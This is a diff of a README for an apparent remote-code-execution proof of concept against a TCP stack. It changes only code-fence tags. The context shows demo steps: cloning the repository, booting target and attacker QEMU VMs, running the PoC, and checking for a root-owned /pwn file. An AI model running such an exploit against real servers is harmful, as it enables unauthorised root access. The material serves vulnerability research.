@@ -32,7 +32,7 @@ The target server VM boots with 2 vCPUs and a virtio-net device with 2 RX queues
 
 1. Clone the repository and run `prepare.sh` to set up the demo environment.
 
-```bash
+```text
 # git clone https://github.com/V4bel/THE-TCP-RCE.git
 # cd THE-TCP-RCE/demo
 # ./prepare.sh
@@ -40,13 +40,13 @@ The target server VM boots with 2 vCPUs and a virtio-net device with 2 RX queues
 
 2. Boot the target server VM in terminal 1.
 
-```bash
+```text
 # ./qemu-nginx.sh
 ```
 
 3. Boot the source VM in terminal 2, then run the PoC inside that VM with the following arguments. The PoC takes a long time to complete because it uses an IP-ID side channel.
 
-```bash
+```text
 # ./qemu-poc.sh
 
 # ./poc eth0 198.19.0.0 192.168.76.2
@@ -54,7 +54,7 @@ The target server VM boots with 2 vCPUs and a virtio-net device with 2 RX queues
 
 4. After the exploit succeeds, check for the root-owned `/pwn` file in the target server VM (terminal 1).
 
-```bash
+```text
 # ls -al /pwn
 -r-------- 1 root root 0 Dec 24 04:52 /pwn
 ```
